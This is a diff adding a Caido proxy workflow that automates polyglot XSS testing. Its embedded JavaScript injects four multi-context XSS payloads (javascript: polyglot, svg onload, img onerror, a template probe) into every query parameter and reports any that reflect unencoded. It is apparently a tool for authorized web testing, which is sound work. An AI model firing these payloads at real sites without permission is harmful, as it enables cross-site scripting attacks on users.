@@ -1,0 +1,91 @@
+{
+  "description": "Fires battle-tested polyglot payloads that break out of MANY contexts at once (HTML, attribute, JS string, URL, title/textarea). One shot to find a reflection you can then refine per-context. Reports any un-encoded landing.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 XSS Variant: Polyglot (multi-context)\n * ============================================================================\n *  WHAT IT DOES\n *    Fires battle-tested polyglot payloads that break out of MANY contexts at\n *    once (HTML, attribute, JS string, URL, title/textarea). One shot to find a\n *    reflection you can then refine per-context. Reports any un-encoded landing.\n *\n *  HOW TO RUN  (ACTIVE \u2014 right-click a request)\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"no request\"); return; }\n  const rid = Math.random().toString(36).slice(2, 8);\n  // Canary-tagged polyglots (benign alert). References: PortSwigger / 0xsobky / Jackmasa.\n  const polyglots = [\n    `jaVasCript:/*-/*\\`/*\\\\\\`/*'/*\"/**/(/* */oNcliCk=alert(${rid}) )//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\\\x3csVg/<sVg/oNloAd=alert(${rid})//>\\\\x3e`,\n    `'\">><marquee><img src=x onerror=confirm(${rid})></marquee>\"></plaintext\\\\></|\\\\><plaintext/onmouseover=prompt(${rid})><script>prompt(${rid})</script>`,\n    `\">'><svg/onload=alert(${rid})>`,\n    `{{${rid}*${rid}}}<script>alert(${rid})</script>`,\n  ];\n  const bodyStr = (b) => { try { if (b && b.toText) return b.toText(); if (b && b.toRaw) return sdk.asString(b.toRaw()); return b ? sdk.asString(b) : \"\"; } catch (e) { return \"\"; } };\n  const params = (request.getQuery() || \"\").split(\"&\").filter(Boolean).map((p) => p.split(\"=\")[0]);\n  if (!params.length) { sdk.console.log(\"Polyglot XSS: no query params.\"); return; }\n  const send = async (name, pl) => {\n    const spec = request.toSpec();\n    const parts = (request.getQuery() || \"\").split(\"&\").filter(Boolean);\n    let done = false;\n    const q = parts.map((p) => { const n = p.split(\"=\")[0]; if (n === name) { done = true; return n + \"=\" + encodeURIComponent(pl); } return p; });\n    if (!done) q.push(name + \"=\" + encodeURIComponent(pl));\n    try { spec.setQuery(q.join(\"&\")); } catch (e) { try { spec.setPath(request.getPath() + \"?\" + q.join(\"&\")); } catch (e2) {} }\n    return sdk.requests.send(spec);\n  };\n  let hit = false;\n  for (const name of params) for (const pl of polyglots) {\n    let res; try { res = await send(name, pl); } catch (e) { continue; }\n    const body = bodyStr(res.response.getBody());\n    // Look for distinctive fragments surviving un-encoded.\n    if (body && (body.indexOf(\"onload=alert(\" + rid) !== -1 || body.indexOf(\"onerror=confirm(\" + rid) !== -1 || body.indexOf(\"<script>alert(\" + rid) !== -1 || body.indexOf(\"onmouseover=prompt(\" + rid) !== -1)) {\n      hit = true;\n      sdk.console.log(`[XSS/polyglot] param \"${name}\" reflects executable markup.`);\n      await sdk.findings.create({ title: `XSS (polyglot hit) \u2014 \"${name}\"`, description: `Parameter \"${name}\" on ${request.getMethod()} ${request.getPath()} (${request.getHost()}) reflected a polyglot's executable fragment un-encoded. Narrow it to the exact context with the attribute/script-context probers, confirm in a browser. See payloads/xss/.`, reporter: \"Active: XSS Polyglot\", request: res.request });\n      break;\n    }\n  }\n  if (!hit) sdk.console.log(\"Polyglot XSS: nothing executable reflected. Try payloads/xss/waf-bypass.txt and the DOM-sink scanner.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "166ae0f3-587b-453d-abd3-eab86cc70d62",
+  "kind": "active",
+  "name": "XSS Variant: Polyglot (multi-context)"
+}
